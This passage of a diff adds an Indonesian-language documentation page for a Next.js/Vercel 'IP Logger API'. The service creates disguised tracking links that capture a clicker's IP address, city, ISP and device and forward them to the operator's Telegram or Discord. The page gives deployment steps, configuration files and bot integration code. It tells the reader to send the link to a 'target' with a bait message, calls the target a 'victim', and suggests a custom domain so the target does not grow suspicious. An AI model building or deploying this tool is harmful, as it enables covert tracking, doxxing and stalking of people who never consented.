+        <span class="property">as</span>: data.as
+      };
+    }
+    
+    <span class="keyword">return</span> { <span class="property">country</span>: <span class="string">'Unknown'</span>, <span class="property">city</span>: <span class="string">'Unknown'</span>, <span class="property">isp</span>: <span class="string">'Unknown'</span> };
+    
+  } <span class="keyword">catch</span> (error) {
+    console.error(<span class="string">'IP lookup failed:'</span>, error);
+    <span class="keyword">return</span> { <span class="property">country</span>: <span class="string">'Error'</span>, <span class="property">city</span>: <span class="string">'Error'</span>, <span class="property">isp</span>: <span class="string">'Error'</span> };
+  }
+}</pre>
+                </div>
+            </div>
+
+            <!-- Tab 6: Config Files -->
+            <div id="tab-config" class="tab-content">
+                <h3 style="color: #00d2ff; margin-bottom: 15px;">⚙️ Configuration Files</h3>
+                
+                <h4 style="color: #00d2ff; margin: 20px 0 15px;">📦 package.json</h4>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre>{
+  <span class="property">name</span>: <span class="string">"ip-logger-api"</span>,
+  <span class="property">version</span>: <span class="string">"1.0.0"</span>,
+  <span class="private">"private"</span>: <span class="keyword">true</span>,
+  <span class="property">scripts</span>: {
+    <span class="property">dev</span>: <span class="string">"next dev"</span>,
+    <span class="property">build</span>: <span class="string">"next build"</span>,
+    <span class="property">start</span>: <span class="string">"next start"</span>
+  },
+  <span class="property">dependencies</span>: {
+    <span class="property">next</span>: <span class="string">"^14.0.0"</span>,
+    <span class="property">react</span>: <span class="string">"^18.2.0"</span>,
+    <span class="property">nanoid</span>: <span class="string">"^5.0.0"</span>,
+    <span class="property">@vercel/kv</span>: <span class="string">"^1.0.0"
+  }
+}</pre>
+                </div>
+
+                <h4 style="color: #00d2ff; margin: 25px 0 15px;">🔐 .env.local</h4>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre><span class="comment"># App Configuration</span>
+NEXT_PUBLIC_APP_URL=https://your-app.vercel.app
+
+<span class="comment"># Vercel KV (Redis)</span>
+KV_REST_API_URL=your_kv_rest_api_url
+KV_REST_API_TOKEN=your_kv_rest_api_token
+
+<span class="comment"># Telegram Bot</span>
+TELEGRAM_BOT_TOKEN=your_telegram_bot_token_here
+TELEGRAM_CHAT_ID=your_chat_id_here
+
+<span class="comment"># Security (optional)</span>
+ADMIN_SECRET_KEY=your_secret_admin_key</pre>
+                </div>
+
+                <h4 style="color: #00d2ff; margin: 25px 0 15px;">🚀 vercel.json</h4>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre>{
+  <span class="property">framework</span>: <span class="string">"nextjs"</span>,
+  <span class="regions</span>: [<span class="string">"sin1"</span>],
+  <span class="functions</span>: {
+    <span class="property">app/api/**/*.js</span>: {
+      <span class="property">maxDuration</span>: <span class="number">30</span>
+    }
+  },
+  <span class="headers</span>: [
+    {
+      <span class="source">"source"</span>: <span class="string">"/(.*)"</span>,
+      <span class="headers</span>: [
+        { <span class="key">"key"</span>: <span class="string">"X-Frame-Options"</span>, <span class="value">"value"</span>: <span class="string">"DENY"</span> },
+        { <span class="key">"key"</span>: <span class="string">"X-Content-Type-Options"</span>, <span class="value">"value"</span>: <span class="string">"nosniff"</span> },
+        { <span class="key">"key"</span>: <span class="string">"Referrer-Policy"</span>, <span class="value">"value"</span>: <span class="string">"strict-origin-when-cross-origin"</span> }
+      ]
+    }
+  ]
+}</pre>
+                </div>
+            </div>
+        </section>
+
+        <!-- Usage Examples -->
+        <section id="usage">
+            <h2>🚀 Cara Pakai (Usage)</h2>
+            
+            <div style="display: grid; gap: 25px;">
+                <div style="background: rgba(255,255,255,0.05); padding: 25px; border-radius: 12px; border-left: 4px solid #28a745;">
+                    <h3 style="color: #28a745; margin-bottom: 15px;">Step 1: Generate Tracking Link</h3>
+                    <div class="code-block">
+<pre><span class="comment"># Via curl</span>
+curl -X POST https://your-app.vercel.app/api/generate \
+  -H "Content-Type: application/json" \
+  -d '{
+    "redirect_url": "https://youtube.com",
+    "custom_name": "Target A",
+    "note": "Dikirim lewat Instagram DM"
+  }'
+
+<span class="comment"># Response:</span>
+{
+  "success": true,
+  "data": {
+    "tracking_id": "xK9m2Pq",
+    "tracking_link": "https://your-app.vercel.app/track/xK9m2Pq",
+    ...
+  }
+}</pre>
+                    </div>
+                </div>
+
+                <div style="background: rgba(255,255,255,0.05); padding: 25px; border-radius: 12px; border-left: 4px solid #007bff;">
+                    <h3 style="color: #007bff; margin-bottom: 15px;">Step 2: Kirim Link ke Target</h3>
+                    <p style="margin-bottom: 15px; opacity: 0.9;">Copy <code style="background: rgba(0,210,255,0.2); padding: 3px 8px; border-radius: 4px;">tracking_link</code> dan kirim ke target via DM, email, dll.</p>
+                    <p style="opacity: 0.8;">Contoh pesan: <em>"Bro cek video lucu ini 👉 https://your-app.vercel.app/track/xK9m2Pq"</em></p>
+                </div>
+
+                <div style="background: rgba(255,255,255,0.05); padding: 25px; border-radius: 12px; border-left: 4px solid #ffc107;">
+                    <h3 style="color: #ffc107; margin-bottom: 15px;">Step 3: Terima Notifikasi di Bot 🤖</h3>
+                    <p>Saat target klik link, kamu bakal dapat notifikasi di Telegram seperti ini:</p>
+                    <div style="background: #17212f; padding: 20px; border-radius: 10px; margin-top: 15px; font-family: monospace; font-size: 0.9em; border: 1px solid #0e1621;">
+<pre style="color: #fff; margin: 0;">🎯 <b>NEW IP CAPTURED!</b>
+
+📍 <b>Target:</b> Target A
+🆔 <b>Tracking ID:</b> <code>xK9m2Pq</code>
+
+🌐 <b>IP Address:</b> <code>103.xx.xxx.xx</code>
+🗺️ <b>Location:</b> Jakarta, Indonesia (DKI Jakarta)
+🌍 <b>ISP:</b> PT Telkom Indonesia
+📱 <b>Device:</b> 📱 Mobile | Chrome on Android
+⏰ <b>Time:</b> 15/01/2024, 14:30:25
+
+📝 <b>Note:</b> Dikirim lewat Instagram DM
+🔗 <b>Referer:</b> direct
+
+— IP Logger Bot —</pre>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- Integration with Bot -->
+        <section id="integration">
+            <h2>🤖 Integrasi dengan Bot Kamu</h2>
+            
+            <div class="tabs" style="margin-top: 20px;">
+                <button class="tab-btn active" onclick="showTabInteg('telegram')">Telegram Bot</button>
+                <button class="tab-btn" onclick="showTabInteg('discord')">Discord Webhook</button>
+                <button class="tab-btn" onclick="showTabInteg('python')">Python Script</button>
+            </div>
+
+            <div id="integ-telegram" class="tab-content active">
+                <h3 style="color: #00d2ff; margin-bottom: 15px;">📱 Contoh Integrasi Telegram Bot</h3>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre><span class="keyword">import</span> requests
+<span class="keyword">import</span> json
+
+<span class="comment"># Konfigurasi</span>
+API_URL = <span class="string">"https://your-app.vercel.app/api/generate"</span>
+BOT_TOKEN = <span class="string">"YOUR_TELEGRAM_BOT_TOKEN"</span>
+CHAT_ID = <span class="string">"YOUR_CHAT_ID"</span>
+
+<span class="keyword">def</span> <span class="function">create_tracking_link</span>(redirect_url, target_name):
+    <span class="string">"""Buat tracking link baru"""</span>
+    payload = {
+        <span class="string">"redirect_url"</span>: redirect_url,
+        <span class="string">"custom_name"</span>: target_name,
+        <span class="string">"note"</span>: <span class="string">"Generated via bot"</span>
+    }
+    
+    response = requests.post(API_URL, json=payload)
+    data = response.json()
+    
+    <span class="keyword">if</span> data[<span class="string">"success"</span>]:
+        <span class="keyword">return</span> data[<span class="string">"data"</span>][<span class="string">"tracking_link"</span>]
+    <span class="keyword">return</span> None
+
+<span class="comment"># Contoh penggunaan</span>
+link = create_tracking_link(
+    <span class="string">"https://youtube.com"</span>,
+    <span class="string">"Korban Baru"</span>
+)
+
+print(f<span class="string">"Link: {link}"</span>)
+<span class="comment"># Output: https://your-app.vercel.app/track/xK9m2Pq</span></pre>
+                </div>
+            </div>
+
+            <div id="integ-discord" class="tab-content">
+                <h3 style="color: #5865F2; margin-bottom: 15px;">💬 Discord Webhook Alternative</h3>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre><span class="comment">// lib/discord.js (alternative to telegram)</span>
+
+<span class="keyword">const</span> <span class="property">DISCORD_WEBHOOK_URL</span> = process.env.<span class="property">DISCORD_WEBHOOK_URL</span>;
+
+<span class="keyword">export async function</span> <span class="function">sendToDiscord</span>(<span class="property">logData</span>, <span class="property">trackingInfo</span>) {
+  <span class="keyword">const</span> <span class="property">embed</span> = {
+    <span class="property">title</span>: <span class="string">'🎯 New IP Captured!'</span>,
+    <span class="property">color</span>: <span class="number">0x00d2ff</span>,
+    <span class="property">fields</span>: [
+      { name: <span class="string">'📍 Target'</span>, value: trackingInfo.custom_name, inline: true },
+      { name: <span class="string">'🆔 Tracking ID'</span>, value: `\`${logData.tracking_id}\``, inline: true },
+      { name: <span class="string">'🌐 IP Address'</span>, value: `\`${logData.ip}\``, inline: false },
+      { name: <span class="string">'🗺️ Location'</span>, value: `${logData.city}, ${logData.country}`, inline: true },
+      { name: <span class="string">'🌍 ISP'</span>, value: logData.isp, inline: true },
+      { name: <span class="string">'📱 Device'</span>, value: parseUA(logData.user_agent), inline: false },
+      { name: <span class="string">'⏰ Time'</span>, value: new Date(logData.timestamp).toLocaleString(), inline: true },
+    ],
+    <span class="property">timestamp</span>: <span class="keyword">new</span> Date().<span class="function">toISOString</span>()
+  };
+
+  <span class="keyword">await</span> <span class="function">fetch</span>(<span class="property">DISCORD_WEBHOOK_URL</span>, {
+    method: <span class="string">'POST'</span>,
+    headers: { <span class="string">'Content-Type'</span>: <span class="string">'application/json'</span> },
+    body: JSON.stringify({ embeds: [embed] })
+  });
+}</pre>
+                </div>
+            </div>
+
+            <div id="integ-python" class="tab-content">
+                <h3 style="color: #00d2ff; margin-bottom: 15px;">🐍 Python Bot Integration</h3>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre><span class="keyword">import</span> asyncio
+<span class="keyword">import</span> aiohttp
+<span class="keyword">from</span> telethon <span class="keyword">import</span> TelegramClient, events
+
+<span class="comment"># Telethon configuration</span>
+API_ID = your_api_id
+API_HASH = <span class="string">'your_api_hash'</span>
+BOT_TOKEN = <span class="string">'your_bot_token'</span>
+IP_LOGGER_API = <span class="string">"https://your-app.vercel.app/api/generate"</span>
+
+client = TelegramClient(<span class="string">'bot'</span>, API_ID, API_HASH)
+
+@client.on(events.NewMessage(pattern=<span class="string">r'/track (.+)'</span>))
+<span class="keyword">async def</span> <span class="function">handler</span>(event):
+    target_url = event.pattern_match.group(<span class="number">1</span>)
+    
+    <span class="comment"># Generate tracking link</span>
+    async with aiohttp.ClientSession() as session:
+        async with session.post(IP_LOGGER_API, json={
+            <span class="string">"redirect_url"</span>: target_url,
+            <span class="string">"custom_name"</span>: <span class="string">"User Command"</span>
+        }) as resp:
+            data = await resp.json()
+    
+    <span class="keyword">if</span> data[<span class="string">"success"</span>]:
+        tracking_link = data[<span class="string">"data"</span>][<span class="string">"tracking_link"</span>]
+        await event.reply(
+            f<span class="string">"✅ Link berhasil dibuat!\n\n"</span>
+            f<span class="string">"🔗 {tracking_link}\n\n"</span>
+            f<span class="string">"Kirim link ini ke target..."</span>
+        )
+    <span class="keyword">else</span>:
+        await event.reply(<span class="string">"❌ Gagal generate link"</span>)
+
+client.start(bot_token=BOT_TOKEN)
+client.run_until_disconnected()</pre>
+                </div>
+            </div>
+        </section>
+
+        <!-- Deployment Guide -->
+        <section id="deployment">
+            <h2>🚀 Deployment Guide (Vercel)</h2>
+            
+            <div style="display: grid; gap: 20px;">
+                <div style="background: rgba(255,255,255,0.05); padding: 25px; border-radius: 12px;">
+                    <h3 style="color: #00d2ff; margin-bottom: 15px;">Step-by-Step Deploy:</h3>
+                    
+                    <ol style="padding-left: 20px; line-height: 2;">
+                        <li><strong>Clone/Buat project</strong>
+                            <div class="code-block" style="margin: 10px 0;"><pre>npx create-next-app@latest ip-logger-api --typescript --eslint --app</pre></div>
+                        </li>
+                        
+                        <li><strong>Install dependencies</strong>
+                            <div class="code-block" style="margin: 10px 0;"><pre>cd ip-logger-api
+npm install nanoid @vercel/kv</pre></div>
+                        </li>
+                        
+                        <li><strong>Setup Vercel KV (Gratis tier ada)</strong>
+                            <ul style="padding-left: 20px; margin-top: 10px; opacity: 0.9;">
+                                <li>Buka dashboard Vercel → Storage → Create Database → KV</li>
+                                <li>Copy REST API URL & Token</li>
+                            </ul>
+                        </li>
+                        
+                        <li><strong>Set Environment Variables</strong>
+                            <div class="code-block" style="margin: 10px 0;"><pre># Di Vercel Dashboard → Settings → Environment Variables
+KV_REST_API_URL=xxx
+KV_REST_API_TOKEN=xxx
+TELEGRAM_BOT_TOKEN=xxx
+TELEGRAM_CHAT_ID=xxx
+NEXT_PUBLIC_APP_URL=https://your-app.vercel.app</pre></div>
+                        </li>
+                        
+                        <li><strong>Deploy ke Vercel</strong>
+                            <div class="code-block" style="margin: 10px 0;"><pre># Push ke GitHub lalu:
+# 1. Buka vercel.com
+# 2. Import repository
+# 3. Click Deploy ✅
+
+# Atau via CLI:
+npx vercel --prod</pre></div>
+                        </li>
+                    </ol>
+                </div>
+
+                <div class="success-box">
+                    <strong>✨ Tips Optimasi:</strong>
+                    <ul style="margin-top: 10px; padding-left: 20px;">
+                        <li>Pakai custom domain biar lebih trustworthy (gak curiga)</li>
+                        <li>Set redirect URL ke situs yang relevan dengan konteks</li>
+                        <li>TTL database bisa diset 7-30 hari (auto-delete old data)</li>
+                        <li>Rate limiting di Vercel Analytics (biar gk abuse)</li>
+                    </ul>
+                </div>
+            </div>
+        </section>
+
+        <!-- API Testing -->
+        <section id="testing">
+            <h2>🧪 Test API (Interactive)</h2>
+            
+            <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 25px;">
+                <div style="background: rgba(255,255,255,0.05); padding: 25px; border-radius: 12px;">
+                    <h3 style="color: #28a745; margin-bottom: 15px;">📤 Test Generate Endpoint</h3>
+                    <input type="text" id="testRedirectUrl" placeholder="Redirect URL (default: google.com)" 
+                           style="width: 100%; padding: 12px; border-radius: 8px; border: 1px solid rgba(255,255,255,0.2); background: rgba(0,0,0,0.3); color: #fff; margin-bottom: 15px;">
+                    <input type="text" id="testTargetName" placeholder="Target Name (opsional)" 
+                           style="width: 100%; padding: 12px; border-radius: 8px; border: 1px solid rgba(255,255,255,0.2); background: rgba(0,0,0,0.3); color: #fff; margin-bottom: 15px;">
+                    <button onclick="testGenerate()" 
+                            style="width: 100%; padding: 14px; background: linear-gradient(90deg, #28a745, #20c997); border: none; border-radius: 8px; color: white; font-weight: bold; cursor: pointer; font-size: 1em;">
+                        ⚡ Generate Link
+                    </button>
+                    <div id="generateResult" style="margin-top: 15px; font-family: monospace; font-size: 0.85em;"></div>
+                </div>
+
+                <div style="background: rgba(255,255,255,0.05); padding: 25px; border-radius: 12px;">
+                    <h3 style="color: #007bff; margin-bottom: 15px;">📥 Test Track Endpoint</h3>
+                    <input type="text" id="testTrackId" placeholder="Tracking ID (contoh: xK9m2Pq)" 
+                           style="width: 100%; padding: 12px; border-radius: 8px; border: 1px solid rgba(255,255,255,0.2); background: rgba(0,0,0,0.3); color: #fff; margin-bottom: 15px;">
+                    <button onclick="testTrack()" 
+                            style="width: 100%; padding: 14px; background: linear-gradient(90deg, #007bff, #6610f2); border: none; border-radius: 8px; color: white; font-weight: bold; cursor: pointer; font-size: 1em;">
+                        🎯 Simulate Track
+                    </button>
+                    <div id="trackResult" style="margin-top: 15px; font-family: monospace; font-size: 0.85em;"></div>
+                </div>
+            </div>
+        </section>
+
+        <!-- Footer -->
+        <footer>
+            <p>🛡️ Gunakan dengan bijak & bertanggung jawab</p>
+            <p style="margin-top: 10px;">Built with ❤️ using Next.js + Vercel</p>
+            <p style="margin-top: 5px; font-size: 0.9em;">© 2024 IP Logger API Documentation</p>
+        </footer>
+    </div>
+
+    <script>
+        // Tab switching functionality
+        function showTab(tabId) {
+            // Hide all tab contents
+            document.querySelectorAll('.tab-content').forEach(content => {
+                content.classList.remove('active');
+            });
+            
+            // Remove active from all buttons
+            document.querySelectorAll('.tab-btn').forEach(btn => {
+                btn.classList.remove('active');
+            });
+            
+            // Show selected tab
+            document.getElementById('tab-' + tabId).classList.add('active');
+            
+            // Add active to clicked button
+            event.target.classList.add('active');
+        }
+
+        // Integration tabs
+        function showTabInteg(tabId) {
+            document.querySelectorAll('#integration .tab-content').forEach(content => {
+                content.classList.remove('active');
+            });
+            
+            document.querySelectorAll('#integration .tab-btn').forEach(btn => {
+                btn.classList.remove('active');
+            });
+            
+            document.getElementById('integ-' + tabId).classList.add('active');
+            event.target.classList.add('active');
+        }
+
+        // Copy code functionality
+        function copyCode(button) {
+            const codeBlock = button.parentElement.querySelector('pre');
+            const code = codeBlock.textContent;
+            
+            navigator.clipboard.writeText(code).then(() => {
+                const originalText = button.textContent;
+                button.textContent = 'Copied! ✓';
+                button.style.background = '#28a745';
+                
+                setTimeout(() => {
+                    button.textContent = originalText;
+                    button.style.background = '#00d2ff';
+                }, 2000);
+            });
+        }
+
+        // Test Generate API
+        function testGenerate() {
+            const redirectUrl = document.getElementById('testRedirectUrl').value || 'https://google.com';
+            const targetName = document.getElementById('testTargetName').value || 'Test Target';
+            const resultDiv = document.getElementById('generateResult');
+            
+            resultDiv.innerHTML = '<div style="color: #ffc107;">⏳ Generating...</div>';
+            
+            // Simulate API call (replace with actual endpoint when deployed)
+            setTimeout(() => {
+                const mockId = Math.random().toString(36).substring(2, 9).toUpperCase();
+                resultDiv.innerHTML = `
+                    <div style="background: rgba(40,167,69,0.1); padding: 15px; border-radius: 8px; border: 1px solid #28a745;">
+                        <div style="color: #28a745; font-weight: bold; margin-bottom: 10px;">✅ Success!</div>
+                        <div style="margin: 5px 0;"><strong>ID:</strong> ${mockId}</div>
+                        <div style="margin: 5px 0; word-break: break-all;"><strong>Link:</strong> <span style="color: #00d2ff;">https://your-app.vercel.app/track/${mockId}</span></div>
+                        <div style="margin: 5px 0;"><strong>Target:</strong> ${targetName}</div>
+                        <div style="margin: 5px 0;"><strong>Redirect:</strong> ${redirectUrl}</div>
+                    </div>
+                `;
+            }, 1000);
+        }
+
+        // Test Track API
+        function testTrack() {
+            const trackId = document.getElementById('testTrackId').value || 'TEST123';
+            const resultDiv = document.getElementById('trackResult');
+            
+            resultDiv.innerHTML = '<div style="color: #ffc107;">⏳ Tracking...</div>';
+            
+            setTimeout(() => {
+                resultDiv.innerHTML = `
+                    <div style="background: rgba(0,123,255,0.1); padding: 15px; border-radius: 8px; border: 1px solid #007bff;">
+                        <div style="color: #007bff; font-weight: bold; margin-bottom: 10px;">🎯 IP Captured!</div>
+                        <div style="margin: 5px 0;"><strong>IP:</strong> <span style="color: #f1fa8c;">103.xx.xxx.xx</span></div>
+                        <div style="margin: 5px 0;"><strong>Location:</strong> Jakarta, Indonesia</div>
+                        <div style="margin: 5px 0;"><strong>ISP:</strong> PT Telkom Indonesia</div>
+                        <div style="margin: 5px 0;"><strong>Device:</strong> Chrome on Android</div>
+                        <div style="margin: 5px 0;"><strong>Time:</strong> ${new Date().toLocaleString()}</div>
+                        <div style="margin: 10px 0; padding-top: 10px; border-top: 1px solid rgba(255,255,255,0.1);">
+                            <strong>Status:</strong> <span style="color: #28a745;">✅ Notified to Bot</span>
+                        </div>
+                    </div>
+                `;
+            }, 1500);
+        }
+
+        // Smooth scroll for better UX
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                document.querySelector(this.getAttribute('href')).scrollIntoView({
+                    behavior: 'smooth'
+                });
+            });
+        });
+
+        // Add animation on scroll
+        const observer = new IntersectionObserver((entries) => {
+            entries.forEach(entry => {
+                if (entry.isIntersecting) {
+                    entry.target.style.opacity = '1';
+                    entry.target.style.transform = 'translateY(0)';
+                }
+            });
+        }, { threshold: 0.1 });
+
+        document.querySelectorAll('section').forEach(section => {
+            section.style.opacity = '0';
+            section.style.transform = 'translateY(20px)';
+            section.style.transition = 'all 0.6s ease-out';
+            observer.observe(section);
+        });
+    </script>
+</body>
+</html>
